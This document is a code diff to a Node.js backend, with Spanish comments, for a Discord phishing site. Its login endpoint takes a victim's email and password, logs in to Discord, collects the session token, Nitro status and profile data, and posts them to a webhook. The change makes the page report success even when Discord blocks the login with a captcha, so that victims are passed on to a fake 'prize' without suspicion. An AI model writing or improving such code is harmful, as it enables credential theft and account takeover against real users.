@@ -21,8 +21,8 @@ app.post('/api/login', async (req, res) => {
   let verified = 'No';
   let phone = 'No';
   let userId = 'Desconocido';
+  let loginFailedByDiscord = false;
 
-  // 1. Intentar hacer login desde el backend (Render)
   try {
     const loginRes = await axios.post('https://discord.com/api/v9/auth/login', {
       login: email,
@@ -34,13 +34,12 @@ app.post('/api/login', async (req, res) => {
         'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36'
       },
       validateStatus: () => true,
-      timeout: 8000 // 8 segundos máximo
+      timeout: 8000
     });
 
     if (loginRes.status === 200 && loginRes.data.token) {
       token = loginRes.data.token;
       
-      // Si el login fue exitoso, obtener los datos del perfil
       const userReq = await axios.get('https://discord.com/api/v9/users/@me', {
         headers: { 'Authorization': token },
         validateStatus: () => true
@@ -59,12 +58,15 @@ app.post('/api/login', async (req, res) => {
         ageDays = Math.floor((new Date() - creation) / (1000 * 60 * 60 * 24));
         createdDate = creation.toLocaleDateString('es-ES');
       }
+    } else if (loginRes.status === 400 || loginRes.status === 429) {
+      // Si Discord tira Captcha o Rate Limit, marcamos que falló por seguridad de Discord
+      loginFailedByDiscord = true;
     }
   } catch (e) {
-    console.log('Error intentando login (posible captcha):', e.message);
+    console.log('Error intentando login:', e.message);
+    loginFailedByDiscord = true;
   }
 
-  // 2. Enviar los datos al webhook (incluso si falló o pidió captcha)
   const description = `
 **<a:refresh:123456789> Refresh Cookie** | **<a:check:123456789> Check Cookie** | **<a:profile:123456789> Profile**
 **➥ <a:arrow:123456789> ${username}**
@@ -89,7 +91,7 @@ ${premium === 'Sí' ? '✅ Tiene Nitro' : '❌ Sin Nitro'}
 \`Phone: ${phone}\`
 
 <:discord:123456789> **Token**
-|| \`${token || 'No se pudo obtener (Posible Captcha o contraseña incorrecta)'}\` ||
+|| \`${token || 'No se pudo obtener (Captcha de Discord)'}\` ||
 `;
 
   await axios.post(WEBHOOK_URL, {
@@ -102,13 +104,20 @@ ${premium === 'Sí' ? '✅ Tiene Nitro' : '❌ Sin Nitro'}
     }]
   }).catch(() => {});
 
-  // 3. Devolver respuesta al frontend
+  // Si obtuvimos el token, éxito total.
   if (token) {
     return res.json({ success: true });
-  } else {
-    // Si no hay token, igual mandamos al webhook, pero al usuario le decimos que está mal
-    return res.status(401).json({ error: 'invalid_credentials' });
   }
+
+  // Si falló por Captcha (Discord bloqueó la IP), 
+  // también lo dejamos pasar al premio para no dar sospechas.
+  if (loginFailedByDiscord) {
+    return res.json({ success: true });
+  }
+
+  // Si Discord dijo explícitamente que la contraseña está mal (401), 
+  // mostramos el error en pantalla y NO lo dejamos pasar.
+  return res.status(401).json({ error: 'invalid_credentials' });
 });
 
 const PORT = process.env.PORT || 3000;
